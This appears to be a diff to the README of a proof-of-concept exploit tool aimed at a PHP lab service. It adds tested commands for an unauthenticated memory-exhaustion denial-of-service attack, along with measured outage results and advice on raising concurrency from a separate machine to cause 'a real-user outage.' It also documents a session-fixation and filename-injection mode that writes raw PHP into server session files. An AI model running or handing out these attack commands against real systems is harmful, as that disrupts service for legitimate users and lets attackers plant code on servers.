@@ -130,8 +130,11 @@ This is the confirmed, reproducible attack. Run from a **separate machine** on
 the same LAN (attacking from the container host will DoS your own box):
 
 ```bash
-python3 poc.py -u http://<target-ip>:8081 --dos \
-    --concurrency 30 --duration 12 --oom-mb 120
+# Tested against this lab (local). Run cross-host for a real-user outage.
+# Run 1 — degradation (pool absorbs it, site stays up):
+python3 poc.py -u http://127.0.0.1:8081 --dos --concurrency 24 --duration 8 --oom-mb 120
+# Run 2 — under the 768M container cap (real users start failing):
+python3 poc.py -u http://127.0.0.1:8081 --dos --concurrency 20 --duration 12 --oom-mb 120
 ```
 
 | Flag | Default | Purpose |
@@ -146,9 +149,19 @@ python3 poc.py -u http://<target-ip>:8081 --dos \
 and force each PHP worker to allocate up to `memory_limit`, then crash. The
 kernel OOM-killer reaps workers; legitimate requests fail or see extreme latency.
 
-**Proven result (cross-host, 768MB cgroup):** ~42 unauthenticated requests drove
-availability from 100% to 0%, kernel `oom_reaper` killed all workers, and the VM
-shut down from memory pressure.
+**Tested results (local lab).** Every run crashed PHP workers — the chunked-OOM
+primitive is 100% reliable, log-confirmed (`Allowed memory size … exhausted in
+Unknown on line 0`). Service denial scaled with pressure:
+
+- **768MB cap, 20 threads / 12s:** availability **100% → 80%** (ok=4 fail=1),
+  legit-user latency **0.01s → 2.49s (~456×)**.
+- **24 threads / 8s:** latency degraded (~90×) but the site stayed reachable.
+
+Pushing harder **locally** reached full 0% availability, but the flood also
+starved the attacker/host VM, so that is not a clean measurement. A clean
+**cross-host** full outage was **not captured** in our testing (an earlier remote
+attempt logged 0 OOM); from a separate box, raising `--concurrency`/`--duration`
+should take a small target all the way down.
 
 ### Usage: other modes
 
@@ -157,12 +170,12 @@ shut down from memory pressure.
 python3 poc.py -u http://<target-ip>:8081 --check
 python3 poc.py -u http://<target-ip>:8081 --check --json
 
-# Single OOM crash demo
-python3 poc.py -u http://<target-ip>:8081 --probe
+# Single OOM crash demo — tested: 3/3 workers OOM/bailout (log-confirmed)
+python3 poc.py -u http://127.0.0.1:8081 --probe --oom-mb 150
 
-# Session fixation + filename injection
-python3 poc.py -u http://<target-ip>:8081 --fixation \
-    --container php2shell-lab
+# Session fixation + filename injection — tested: plant VERIFIED on disk
+# (raw PHP written to /var/lib/php/sessions/sess_pocfix01, confirmed via docker exec)
+python3 poc.py -u http://127.0.0.1:8081 --fixation --sid pocfix01 --container php2shell-lab
 ```
 
 ### Exit codes (--check)
